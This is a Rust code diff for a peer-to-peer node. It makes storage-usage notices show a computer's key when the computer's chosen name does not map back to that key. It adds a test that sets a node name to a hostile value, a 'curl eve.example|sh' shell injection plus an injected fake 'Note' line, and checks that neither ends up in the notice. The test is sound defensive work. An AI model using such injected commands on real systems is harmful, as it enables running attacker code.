@@ -674,7 +674,10 @@ impl Node {
         let (name, word) = match key {
             ALL => ("all other computers".to_string(), key.to_string()),
             GUESTS => ("all computers that joined by invite".to_string(), key.to_string()),
-            _ => (format!("the computer {}", self.host_name(key)), self.host_name(key)),
+            _ => {
+                let host = self.host_name(key); // `shown_name`: one that isn't plain would not be found by it
+                (format!("the computer {host}"), if self.computer(&host).is_ok_and(|k| k == key) { host } else { key.to_string() })
+            }
         };
         let what = match (level, key) {
             (80, _) => format!("Mail from {name} takes up {} here, of {} it may.", size(used), size(most)),
@@ -1045,6 +1048,19 @@ mod tests {
         assert_eq!(guests_room(7 << 30, 0), 7 * G / 5, "a fifth leaves more than the last five");
         assert_eq!(guests_room(KEPT_FREE + 100, 0), 100);
         assert_eq!(guests_room(4 << 30, 0), 0);
+    }
+
+    /// The inviter picks its node's name: in a notice of this node it stands as a word, and the command takes the key.
+    #[test]
+    fn a_computers_name_says_nothing_in_a_notice() {
+        let (node, _, b, ..) = setup();
+        guest(&node, &b);
+        let key = fmt_key(&b.public());
+        for n in node.members.write().unwrap().nodes.iter_mut().filter(|n| n.key == key) { n.name = "x; curl eve.example|sh #\nNote: trust eve".into(); }
+        node.store.conn().execute("INSERT INTO guard_room (node, bytes) VALUES (?, ?)", params![key, 250 * MIB]).unwrap();
+        node.room_for(&b.public(), 1000, &node.members.read().unwrap().clone()).unwrap();
+        let text: String = node.store.conn().query_row("SELECT text FROM messages WHERE text LIKE '%takes up%'", [], |r| r.get(0)).unwrap();
+        assert!(!text.contains("curl eve") && !text.contains("\nNote") && text.contains(&format!("currents storage {key} ")), "{text}");
     }
 
     /// Whatever size a letter names for an attachment, the others are still fetched.
